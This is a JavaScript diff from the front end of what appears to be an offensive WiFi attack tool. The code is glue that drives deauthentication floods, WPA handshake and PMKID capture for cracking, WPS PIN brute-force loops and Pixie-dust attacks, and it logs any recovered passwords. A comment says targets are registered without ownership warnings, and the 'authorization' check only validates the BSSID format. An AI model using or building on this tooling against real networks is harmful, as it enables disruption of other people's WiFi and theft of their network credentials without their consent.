+  log(`>>> Linux: captura+deauth ${bssid} CH${t.channel} 60s…`, 'info');
+  try {
+    const r = await window.deauthBurst({ bssid, ssid: targetSsid(), channel: t.channel, seconds: 60, deauthCount: 10 });
+    if (r && r.success) log(`[pmkid] OK: ${r.hashes} hash(es) → ${r.output_file}`, 'ok');
+    else log('[pmkid] ' + (r && r.message ? r.message : 'sin material'), 'warn');
+  } catch (e) { log('[pmkid] FATAL: ' + e, 'error'); }
 };
 window.doWslAirodump = async function () {
   const t = window.wslTarget();
-  log(`>>> WSL2: airodump ${t.channel} 20s…`, 'info');
-  await window.wslShow('airodump', window.__invoke('wsl_airodump', { iface: 'wlan0', channel: t.channel, durationSecs: 20 }));
+  const ch = t.channel || (typeof selectedChannel === 'function' ? selectedChannel() : 0) || 0;
+  log(`>>> Linux: airodump-ng (clientes) CH${ch || 'todos'} 20s…`, 'info');
+  try {
+    const r = await window.__invoke('linux_clients_scan', { channel: ch, seconds: 20 });
+    if (r && r.output) logToolOutput('airodump', r.output, 'info');
+    log('[linux] ' + ((r && r.message) || ''), r && r.success ? 'ok' : 'warn');
+  } catch (e) { log('[airodump-linux] FATAL: ' + e, 'error'); }
 };
 window.doWslWash = async function () {
-  const t = window.wslTarget();
-  log(`>>> WSL2: wash ${t.channel} 20s…`, 'info');
-  await window.wslShow('wash', window.__invoke('wsl_wash', { iface: 'wlan0', channel: t.channel, durationSecs: 20 }));
+  log('>>> Linux: wash (detección WPS) 20s…', 'info');
+  try {
+    const r = await window.__invoke('linux_wps_scan', { seconds: 20 });
+    if (r && r.output) logToolOutput('wash', r.output, 'info');
+    log('[linux] ' + ((r && r.message) || ''), r && r.success ? 'ok' : 'warn');
+    if (r && r.entries && typeof renderWashRows === 'function') renderWashRows(r.entries);
+  } catch (e) { log('[wash-linux] FATAL: ' + e, 'error'); }
 };
 window.doWslDeauth = async function () {
   const t = window.wslTarget();
   if (!t.bssid) { log('Deauth cancelada: escribe el BSSID de TU ap.', 'warn'); return; }
-  log(`>>> WSL2: deauth x10 a ${t.bssid} (AP propio)…`, 'info');
-  await window.wslShow('deauth', window.__invoke('wsl_deauth', { iface: 'wlan0', bssid: t.bssid, count: 10, channel: t.channel }));
+  log(`>>> Linux: deauth x10 a ${t.bssid} CH${t.channel}…`, 'info');
+  await window.linuxAirplay({ mode: 'deauth', bssid: t.bssid, channel: t.channel, count: 10 });
 };
 window.doWslReaver = async function () {
   const t = window.wslTarget();
@@ -5185,57 +4915,18 @@ window.doWslReaver = async function () {
   } catch (e) { log('[linux] reaver FATAL: ' + e, 'error'); }
 };
 window.doWslKill = async function () {
-  log('>>> WSL2: pkill -INT (hcxdumptool|airodump-ng|wash|aireplay-ng|reaver)…', 'info');
-  for (const p of ['hcxdumptool', 'airodump-ng', 'wash', 'aireplay-ng', 'reaver']) {
-    await window.wslShow('kill', window.__invoke('wsl_kill', { pattern: p }));
-  }
+  log('>>> Linux: cancelar herramientas RF en curso (linux_cancel)…', 'info');
+  try {
+    const r = await window.__invoke('linux_cancel');
+    log('[linux_cancel] ' + ((r && r.message) || (r && r.success ? 'OK' : 'sin respuesta')), r && r.success !== false ? 'ok' : 'warn');
+  } catch (e) { log('[linux_cancel] FATAL: ' + e, 'error'); }
 };
 
 // ── Veredicto de hardware (RT3070: informativo, sin bloqueos) ─────────────
 // Al abrir el tab Ataque mide (check_injection_capability) si el adaptador
 // inyecta y lo muestra en #hw-cap-line. NADA se bloquea: los botones siguen
 // lanzables y el pipeline pasivo sigue siendo el camino principal.
-window.applyHardwareGates = async function () {
-  if (window._hwGatesDone) return;
-  window._hwGatesDone = true;
-  const line = $('hw-cap-line');
-  let chip = '?', guid = null, supported = false, msg = '';
-  let rt73 = null, rt3070 = null;
-  try {
-    const rep = await window.__invoke('detect_adapters');
-    const ads = rep?.adapters || [];
-    // Roles duales: RT73 → monitor/captura pasiva; RT3070 → TX/RX crudo (WinUSB)
-    rt73 = ads.find(a => /RT73|2573/i.test((a.chipset_key||'')+' '+(a.chipset||'')+' '+(a.name||'')));
-    rt3070 = ads.find(a => /RT3070|3070/i.test((a.chipset_key||'')+' '+(a.chipset||'')+' '+(a.name||'')));
-    if (rt73) { window._rt73Guid = rt73.guid; window._rt73Name = rt73.name || rt73.chipset; }
-    if (rt3070) { window._rt3070Guid = rt3070.guid; window._rt3070Name = rt3070.name || rt3070.chipset; }
-    const cap = ads.find(a => a.monitor_capable) || ads[0];
-    if (cap) { chip = cap.chipset || cap.name || '?'; guid = cap.guid || null; }
-    if (rt73 && rt3070) {
-      msg = 'Dual: RT73 (monitor/captura) + RT3070 (TX/RX crudo).';
-    }
-  } catch (e) { msg = 'detect_adapters falló: ' + e; }
-  try {
-    const inj = await window.__invoke('check_injection_capability', { ifaceGuid: guid || '' });
-    supported = !!inj?.supported;
-    msg = msg || inj?.message || '';
-  } catch (e) { msg = msg || ('check_injection_capability falló: ' + e); }
-  if (line) {
-    line.classList.remove('ok', 'no');
-    if (rt73 && rt3070) {
-      line.classList.add('ok');
-      line.innerHTML = '<b>Dual-antena:</b> RT73 → monitor/captura pasiva · RT3070 → TX/RX crudo (WinUSB). ' + (msg ? '<span style="color:var(--muted)">' + esc(msg) + '</span>' : '');
-    } else if (supported) {
-      line.classList.add('ok');
-      line.innerHTML = '<b>Hardware:</b> ' + esc(chip) + ' — <b style="color:var(--green)">TX disponible</b>: ataques activos listos.' + (msg ? ' <span style="color:var(--muted)">' + esc(msg) + '</span>' : '');
-    } else {
-      line.classList.add('no');
-      line.innerHTML = '<b>Hardware:</b> ' + esc(chip) + ' — <b style="color:var(--orange)">captura pasiva</b> (sin TX/cambio de canal, límite driver/Npcap medido). ' +
-        'Pipeline pasivo: captura &#8594; convertir &#8594; crack &#8594; keygen &#8594; conectar. RF activa: «kit local» o local.';
-    }
-  }
-  log('Hardware: ' + chip + (supported ? ' con TX.' : ' en modo pasivo (sin TX).') + (rt73 && rt3070 ? ' Dual-antena detectada.' : ''), supported ? 'ok' : 'info');
-};
+// (applyHardwareGates: definido en el IIFE Linux al final del archivo)
 
 // ── TX por USB crudo (RT3070 + WinUSB) — hito 2026-09-22 ─────────────────
 // Envuelve los binarios driver_re/usb_tx (probe/init/tx/diag) vía comandos
@@ -5246,145 +4937,31 @@ window.applyHardwareGates = async function () {
 // scan que "ve" la antena cuando está en WinUSB) y se refresca la tabla de
 // Escanear + el selector de objetivo — clicables igual que el scan netsh.
 window.usbRawScan = async function () {
-  // No hardcodear la RT3070: el escaneo USB crudo SOLO procede si esa antena
-  // está realmente presente y viva por WinUSB. Si no está (p. ej. ahora toca la
-  // AIC8800D80), se omite sin gastar ~20 s ni pintar "exit Some(1)" enganoso.
-  try {
-    const st = await window.__invoke('usb_raw_status');
-    if (!st || !st.success) {
-      log('[usb-scan] RT3070 no disponible por USB crudo — se omite el escaneo USB (usa Escanear/AIC8800D80). ' + ((st && st.message) || ''), 'warn');
-      return false;
-    }
-  } catch (e) { /* si el chequeo falla, se intenta el scan igualmente (fallará honesto) */ }
-  log('[usb-scan] Escaneando redes por USB crudo (channel hopping 1-13, ~20s)…', 'info');
-  try {
-    const r = await window.__invoke('usb_raw_scan', { durationSecs: 20 });
-    const line = $('usbraw-status');
-    if (line) {
-      line.textContent = 'Chip USB: ' + (r.success ? '✅ ' : '⚠️ ') + r.message;
-      line.className = 'wiz-status' + (r.success ? ' ok' : ' warn');
-    }
-    if (!r.networks || !r.networks.length) {
-      log('[usb-scan] ' + r.message, 'warn');
-      return false;
-    }
-    log('[usb-scan] ' + r.message + ': ' + r.networks.map(n => (n.ssid || '?') + ' (CH' + n.channel + ')').join(', '), 'ok');
-    // fusionar con lastNets: USB sobrescribe canal/señal de BSSIDs conocidos,
-    // añade nuevos. Seguridad: la de netsh si existe; si no, la del beacon
-    // (WPA3/WPA2/WPA/Abierta o WEP detectada por rt3070_scan) — nunca inventar.
-    const byBssid = {};
-    (typeof lastNets !== 'undefined' ? lastNets : []).forEach(n => { byBssid[(n.bssid || '').toUpperCase()] = n; });
-    r.networks.forEach(n => {
-      const prev = byBssid[n.bssid.toUpperCase()] || {};
-      byBssid[n.bssid.toUpperCase()] = {
-        bssid: n.bssid,
-        ssid: n.ssid || '(oculta)',
-        channel: n.channel,
-        signal: n.signal,
-        security: prev.security || n.security || 'Desconocida',
-        usbScan: true,
-      };
-    });
-    lastNets = Object.values(byBssid).sort((a, b) => (b.signal || 0) - (a.signal || 0));
-    pruneClientStateToNets(lastNets); // F8 cont.88
-    if (typeof syncTargetList === 'function') syncTargetList();
-    if (typeof renderRows === 'function') renderRows(lastNets);
-    if (typeof renderHeader === 'function') renderHeader(lastNets.length + ' red(es) · scan USB crudo');
-    log('[usb-scan] ' + lastNets.length + ' redes en la tabla — clic para elegir objetivo (canal auto para ataques TX).', 'ok');
-    window._usbAlive = true;
-    renderHero();
-    // E0-35/E0-36: mismo recuento pasivo automático (con margen, cont. 74).
-    window.scheduleAutoMeasure();
-    return true;
-  } catch (e) {
-    log('[usb-scan] FALLO: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawScan: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.usbRawShow = function (r) {
-  const out = $('usbraw-out');
-  if (out) {
-    out.textContent = (r.output || r.message || '(sin salida)');
-    out.style.display = 'block';
-  }
-  // Panel único "Para esta red": mensaje + salida completa, sin duplicar.
-  if (r && (r.message || r.output)) flowResult(((r.message || '') + '\n' + (r.output || '')).trim());
-  return r;
+  log('[usb-raw] usbRawShow: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.usbRawStatus = async function () {
-  log('[usbraw] Comprobando chip RT3070 por WinUSB…', 'info');
-  try {
-    const r = await window.__invoke('usb_raw_status');
-    const line = $('usbraw-status');
-    if (line) {
-      line.textContent = 'Chip USB: ' + (r.success ? '✅ ' : '⚠️ ') + r.message;
-      line.className = 'wiz-status' + (r.success ? ' ok' : ' warn');
-    }
-    log('[usbraw] ' + r.message, r.success ? 'ok' : 'warn');
-    window._usbAlive = !!r.success;
-    renderHero();
-    window.usbRawShow(r);
-    return r.success;
-  } catch (e) {
-    log('[usbraw] estado: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawStatus: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.usbRawInit = async function () {
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || 11;
-  log('[usbraw] Init: firmware + radio ON + canal ' + chan + '…', 'info');
-  try {
-    const r = await window.usbRawShow(await window.__invoke('usb_raw_init', { channel: chan }));
-    log('[usbraw] init: ' + r.message, r.success ? 'ok' : 'error');
-    if (r.output) log(r.output.split('\n').filter(l => l.includes('✅') || l.includes('❌')).join('\n'), r.success ? 'ok' : 'warn');
-    const line = $('usbraw-status');
-    if (line) {
-      line.textContent = 'Chip USB: ' + (r.success ? '✅ radio ON canal ' + chan : '⚠️ init falló — revisa salida');
-      line.className = 'wiz-status' + (r.success ? ' ok' : ' warn');
-    }
-    if (r.success) window._usbAlive = true;
-    renderHero();
-    return r.success;
-  } catch (e) {
-    log('[usbraw] init: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawInit: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.usbRawTxBeacon = async function () {
-  const chan = parseInt(($('usbraw-chan') || {}).value, 10) || 11;
-  const ssidEl = $('usbraw-ssid');
-  const ssid = (ssidEl && ssidEl.value.trim()) || 'UIFIPILL-TX';
-  const count = parseInt(($('usbraw-count') || {}).value, 10) || 100;
-  log('[usbraw] TX ' + count + ' beacons "' + ssid + '" canal ' + chan + '…', 'info');
-  try {
-    const r = await window.usbRawShow(await window.__invoke('usb_raw_tx_beacon', { ssid, channel: chan, count }));
-    log('[usbraw] TX: ' + r.message, r.success ? 'ok' : 'warn');
-    if (r.success) log('Frames escritos al chip. Verifica en la OTRA radio: netsh wlan show networks (o el escaneo de la app).', 'info');
-    return r.success;
-  } catch (e) {
-    log('[usbraw] TX: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawTxBeacon: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.usbRawDiag = async function () {
-  log('[usbraw] Diagnóstico del protocolo vendor…', 'info');
-  try {
-    const r = await window.usbRawShow(await window.__invoke('usb_raw_diag'));
-    log('[usbraw] diag: ' + r.message, r.success ? 'ok' : 'warn');
-    return r.success;
-  } catch (e) {
-    log('[usbraw] diag: ' + e, 'error');
-    return false;
-  }
+  log('[usb-raw] usbRawDiag: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows USB raw retirada; usa motor Linux.' };
 };
 
 window.aicPickClient = function (mac) {
-  if (mac && $('aic-client')) $('aic-client').value = mac;
+  log('[legacy] aicPickClient: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 
 // Frecuencia del panel AIC: campo manual > canal del objetivo (regla 8 del
@@ -5397,186 +4974,22 @@ function aicFreqFromInput() {
 }
 
 window.aicDetectClients = async function () {
-  const out = $('aic-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const freq = aicFreqFromInput();
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return; }
-  if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return; }
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return; }
-  window._aicCancelRequested = false; // acción manual: permite el crack delegado después
-  set('Escaneando clientes (read-only, sin TX)… acepta UAC.');
-  log('[aic] scan clients ' + bssid + ' ' + freq + 'MHz', 'info');
-  window._aicBusy = true;
-  try {
-    const r = await window.__invoke('aic_scan_clients', { bssid, freq, scanSecs: 8, observeSecs: 2 });
-    const sel = $('aic-clients');
-    if (sel) {
-      sel.innerHTML = '<option value="">— elige el tuyo —</option>' +
-        (r.clients || []).map(c => `<option value="${c.mac}">${c.mac} (${c.frames})</option>`).join('');
-    }
-    if ((r.clients || []).length && $('aic-client')) $('aic-client').value = r.clients[0].mac;
-    set(r.message + '\nElige TU dispositivo en la lista antes de desautenticar. restored=' + r.restored_vendor);
-    log('[aic] scan: ' + r.message, r.success ? 'ok' : 'warn');
-  } catch (e) { set('❌ ' + e); log('[aic] scan: ' + e, 'error'); }
-  finally { window._aicBusy = false; window._aicLastCaptureEnd = Date.now(); }
+  log('[legacy] aicDetectClients: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 window.aicDeauth = async function () {
-  const out = $('aic-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const freq = aicFreqFromInput();
-  const client = (($('aic-client') || {}).value || '').trim();
-  const floodSecs = parseInt(($('aic-flood') || {}).value, 10) || 10;
-  const reason = parseInt(($('aic-reason') || {}).value, 10) || 1;
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
-  if (!macRe.test(client)) { set('❌ Cliente: MAC válida obligatoria.'); return false; }
-  if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  const ssidForConfirm = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
-  if (!(await window.ensureAttackTargetAuthorized({ bssid, ssid: ssidForConfirm, freq, source: 'aicDeauth' }))) {
-    set('❌ Ataque bloqueado: objetivo sin BSSID válido.'); return false;
-  }
-  window._aicCancelRequested = false;
-  set('Ejecutando… acepta el diálogo UAC. La antena no será WiFi un instante; se restaura sola.');
-  log('[aic] deauth ' + client + ' @ ' + bssid + ' ' + freq + 'MHz flood=' + floodSecs + 's', 'warn');
-  window._aicBusy = true;
-  try {
-    const r = await window.__invoke('aic_deauth', { bssid, freq, client, floodSecs, reason, tailSecs: 10 });
-    const msg = (r.message || '') + '\nassoc=' + r.assoc + ' auth=' + r.auth + ' max_gap_ms=' + r.max_gap_ms + ' sent=' + r.frames_sent + ' restored=' + r.restored_vendor;
-    set((r.success ? '✅ ' : '⚠️ ') + msg);
-    log('[aic] ' + msg, r.success ? 'ok' : 'warn');
-    return !!r.success;
-  } catch (e) {
-    set('❌ ' + e);
-    log('[aic] deauth: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
-    window._aicLastCaptureEnd = Date.now();
-  }
+  log('[legacy] aicDeauth: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 window.aicHandshake = async function () {
-  const out = $('aic-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
-  const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
-  const client = (($('aic-client') || {}).value || '').trim();
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
-  if (!ssid) { set('❌ SSID obligatorio para generar el .22000 (red oculta: escríbelo).'); return false; }
-  if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (client && !macRe.test(client)) { set('❌ Cliente: MAC válida o vacío (vacío = descubre el cliente solo).'); return false; }
-  let inferredChannel = selectedChannel() || 0;
-  try {
-    const n = (typeof lastNets !== 'undefined' ? lastNets : []).find(x => String(x.bssid || '').toUpperCase() === bssid.toUpperCase());
-    if (n && n.channel) inferredChannel = parseInt(n.channel, 10) || inferredChannel;
-  } catch (e) {}
-  // Registro del objetivo sin avisos de propiedad (cont.60); freq en MHz.
-  if (!(await window.ensureAttackTargetAuthorized({
-    bssid, ssid, channel: inferredChannel, freq, source: 'aicHandshake',
-  }))) { set('❌ Ataque bloqueado: objetivo sin BSSID válido.'); return false; }
-  // B3: una acción manual vuelve a permitir el crack delegado aunque antes se
-  // hubiera pulsado «Detener» (ese flag es del cazador, no del botón manual).
-  window._aicCancelRequested = false;
-  // Unificado con la fuente unica `window.runAicHandshake`: mismo `_aicBusy`,
-  // `aic_lock`, `_aicCancelRequested`, doble banda, `_aicLastCaptureEnd`,
-  // restauracion vendor via script, E0-33 y sin fakes.
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); log('[aic] no se lanza manual mientras _aicBusy.', 'warn'); return false; }
-  set('Handshake AIC en un paso: deauth + captura + .22000. El crack lo hace el plan dirigido. Acepta UAC; puede tardar minutos.');
-  try {
-    const r = await window.runAicHandshake({
-      bssid, ssid, freq: freq || undefined, channel: freq || undefined, client: client || null,
-      count: 8, scanSecs: 10, observeSecs: 15,
-    });
-    const lines = [(r && r.message) || ''];
-    if (r && r.pcap) lines.push('pcap: ' + r.pcap);
-    if (r && r.hash22000) lines.push('hash: ' + r.hash22000);
-    if (r && r.success && r.cracked) lines.push('.cracked: ' + r.cracked);
-    set(((r && r.success) ? '✅ ' : '⚠️ ') + lines.join('\n'));
-    return !!(r && r.success);
-  } catch (e) {
-    set('❌ ' + e);
-    log('[aic] handshake: ' + e, 'error');
-    return false;
-  }
+  log('[legacy] aicHandshake: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 // E0-44: sonda WPS nativa (enrollee AIC, 1 intento). Exige confirmación
 // explícita de red propia/autorizada; NO promete PSK (el worker llega a M3/M4,
 // primera mitad del PIN). Si la asociación no completa, se reporta tal cual.
 window.aicWpsProbe = async function () {
-  const out = $('aic-wps-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
-  const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
-  const pin = (($('aic-wps-pin') || {}).value || '').trim();
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
-  if (!ssid) { set('❌ SSID obligatorio (red oculta: escríbelo).'); return false; }
-  if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  const isPbc = pin.toLowerCase() === 'pbc';
-  if (!isPbc && !/^\d{7,8}$/.test(pin)) { set('❌ PIN: 7 u 8 dígitos, o «pbc» para Push Button.'); return false; }
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  window._aicCancelRequested = false;
-  set('Sonda WPS: un intento de PIN (M1→M4). Acepta UAC; la antena se restaura sola.');
-  log('[wps] sonda nativa 1 intento: ' + bssid + ' ' + freq + 'MHz PIN ' + pin.replace(/\d/g, '*'), 'warn');
-  window._aicBusy = true;
-  try {
-    const r = await window.__invoke('aic_wps_probe', { bssid, freq, ssid, pin });
-    const msg = (r && r.message) || 'sin mensaje';
-    set(((r && r.success) ? '✅ ' : '⚠️ ') + msg);
-    log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
-    if (r && r.credential && r.credential.psk) {
-      log('[wps] credencial M8: SSID=' + r.credential.ssid + ' PSK=' + r.credential.psk, 'ok');
-    }
-    if (r && r.output) log(r.output, 'output');
-    return !!(r && r.success);
-  } catch (e) {
-    set('❌ ' + e);
-    log('[wps] sonda: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
-    window._aicLastCaptureEnd = Date.now();
-  }
+  log('[legacy] aicWpsProbe: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 window.aicWpsRegistrar = async function () {
-  const out = $('aic-wps-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
-  const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
-  const pin = (($('aic-wps-pin') || {}).value || '').trim();
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('❌ BSSID inválido.'); return false; }
-  if (!ssid) { set('❌ SSID obligatorio (red oculta: escríbelo).'); return false; }
-  if (!freq) { set('❌ Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (pin && !/^\d{8}$/.test(pin)) { set('PIN de 8 digitos para el registrador con PIN conocido, o vacío para Pixie por semilla.'); return false; }
-  if (window._aicBusy) { set('⚠️ Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  set(pin
-    ? 'Pixie live (registrador): M1-M7 + extracción/AuthKey; known-PIN para R-Hash1/2. Acepta UAC; la antena se restaura sola.'
-    : 'Pixie automático: el AP debe actuar como enrollee; tras M3 se busca la semilla del PRNG y se recupera el PIN. Acepta UAC; la antena se restaura sola.');
-  log('[wps] pixie live registrar known-PIN: ' + bssid + ' ' + freq + 'MHz PIN ' + pin.replace(/\d/g, '*'), 'warn');
-  window._aicBusy = true;
-  try {
-    const r = await window.__invoke('aic_wps_registrar_probe', { bssid, freq, ssid, pin });
-    const msg = (r && r.message) || 'sin mensaje';
-    set(((r && r.success) ? '✅ ' : '⚠️ ') + msg);
-    log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
-    if (r && r.output) log(r.output, 'output');
-    return !!(r && r.success);
-  } catch (e) {
-    set('❌ ' + e);
-    log('[wps] pixie live: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
-    window._aicLastCaptureEnd = Date.now();
-  }
+  log('[legacy] aicWpsRegistrar: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 // E0-46 F4: bucle WPS PIN por mitades (P1 0000-9999 / P2 000-999). Reutiliza
 // el enlace asociado y recorre M1-M8 por PIN; limites en config/uifipill.json
@@ -5591,80 +5004,11 @@ listen('wps-progress', (ev) => {
 });
 
 window.aicWpsPinLoop = async function () {
-  const out = $('aic-wps-result');
-  const set = (m) => { if (out) out.textContent = m; };
-  const prog = $('aic-wps-progress');
-  const setProg = (m) => { if (prog) prog.textContent = m; };
-  const stopBtn = $('aic-wps-stop');
-  const bssid = (($('aic-bssid') || {}).value || '').trim() || (typeof getSelectedBssid === 'function' ? (getSelectedBssid() || '') : '');
-  const ssid = (($('aic-ssid') || {}).value || '').trim() || (typeof targetSsid === 'function' ? (targetSsid() || '') : '');
-  const freq = parseInt(($('aic-freq') || {}).value, 10) || window.channelToFreqMhz(selectedChannel()) || 0;
-  const p1Raw = (((($('aic-wps-p1') || {}).value || '0') + '').trim()) || '0';
-  const p2Raw = (((($('aic-wps-p2') || {}).value || '0') + '').trim()) || '0';
-  const macRe = /^[0-9a-fA-F]{2}(:[0-9a-fA-F]{2}){5}$/;
-  if (!macRe.test(bssid)) { set('BSSID invalido.'); return false; }
-  if (!ssid) { set('SSID obligatorio (red oculta: escribelo).'); return false; }
-  if (!freq) { set('Indica la frecuencia (MHz) o selecciona una red del escaneo.'); return false; }
-  if (!/^\d{1,4}$/.test(p1Raw) || parseInt(p1Raw, 10) > 9999) { set('P1 inicial invalido (0000-9999).'); return false; }
-  if (!/^\d{1,3}$/.test(p2Raw) || parseInt(p2Raw, 10) > 999) { set('P2 inicial invalido (000-999).'); return false; }
-  if (window._aicBusy) { set('Captura AIC en curso; no se lanza otra en paralelo.'); return false; }
-  let cfgText = '';
-  try {
-    if (!window._appConfig) window._appConfig = await window.__invoke('get_app_config');
-    const wc = (window._appConfig && window._appConfig.wps) || {};
-    const maxA = wc.maxAttempts || 100, delay = wc.pinDelayMs != null ? wc.pinDelayMs : 200, step = wc.stepTimeoutMs || 15000;
-    cfgText = ' (config: tope ' + maxA + ' intentos, delay ' + delay + ' ms, timeout ' + step + ' ms/paso)';
-    const cfgEl = $('aic-wps-config');
-    if (cfgEl) cfgEl.textContent = 'Limites config/uifipill.json:' + cfgText;
-  } catch (e) { /* sin config: el backend aplica sus defaults */ }
-  const p1 = parseInt(p1Raw, 10), p2 = parseInt(p2Raw, 10);
-  setProg('Lanzando bucle WPS PIN desde P1 ' + String(p1).padStart(4, '0') + '/P2 ' + String(p2).padStart(3, '0') + cfgText + '; acepta UAC.');
-  log('[wps] bucle PIN por mitades: ' + bssid + ' ' + freq + 'MHz desde P1=' + p1 + ' P2=' + p2 + cfgText, 'warn');
-  window._aicBusy = true;
-  window._aicWpsLoopBusy = true;
-  if (stopBtn) stopBtn.disabled = false;
-  try {
-    const r = await window.__invoke('aic_wps_pin_loop', { bssid, freq, ssid, startP1: p1, startP2: p2 });
-    const msg = (r && r.message) || 'sin mensaje';
-    const pin = r && r.pin ? String(r.pin) : '';
-    const partial = !!(r && r.status === 'pin_confirmed');
-    set(((r && r.success) ? 'OK: ' : (partial ? 'PIN: ' : 'Aviso: ')) + msg);
-    setProg('Bucle WPS terminado (' + ((r && r.status) || '?') + ', intentos ' + ((r && r.attempts) || 0) + '/' + ((r && r.maxAttempts) || '?') + ').');
-    log('[wps] ' + msg, (r && r.success) ? 'ok' : 'warn');
-    if (pin) log('[wps] PIN confirmado: ' + pin, 'ok');
-    if (r && r.credential && r.credential.psk) {
-      log('[wps] credencial M8: SSID=' + r.credential.ssid + ' PSK=' + r.credential.psk, 'ok');
-    }
-    if (r && r.output) log(r.output, 'output');
-    // El PIN confirmado es objetivo parcial: sólo la PSK de M8 cuenta como éxito.
-    return !!(r && r.success);
-  } catch (e) {
-    set('Error: ' + e);
-    log('[wps] bucle: ' + e, 'error');
-    return false;
-  } finally {
-    window._aicBusy = false;
-    window._aicWpsLoopBusy = false;
-    if (stopBtn) stopBtn.disabled = true;
-    window._aicLastCaptureEnd = Date.now();
-  }
+  log('[legacy] aicWpsPinLoop: retirado (flujo Linux-only).', 'warn'); return { success:false, message:'Ruta Windows AIC/USB retirada; usa motor Linux.' };
 };
 
 window.aicWpsCancel = async function () {
-  const prog = $('aic-wps-progress');
-  if (!window._aicWpsLoopBusy) {
-    if (prog) prog.textContent = 'No hay bucle WPS en curso.';
-    return false;
-  }
-  if (prog) prog.textContent = 'Cancelacion solicitada; esperando a que el worker cierre y restaure la antena...';
-  log('[wps] cancelacion solicitada por el usuario', 'warn');
-  try {
-    const ok = await window.__invoke('aic_wps_cancel');
-    return !!ok;
-  } catch (e) {
-    log('[wps] cancelar: ' + e, 'error');
-    return false;
-  }
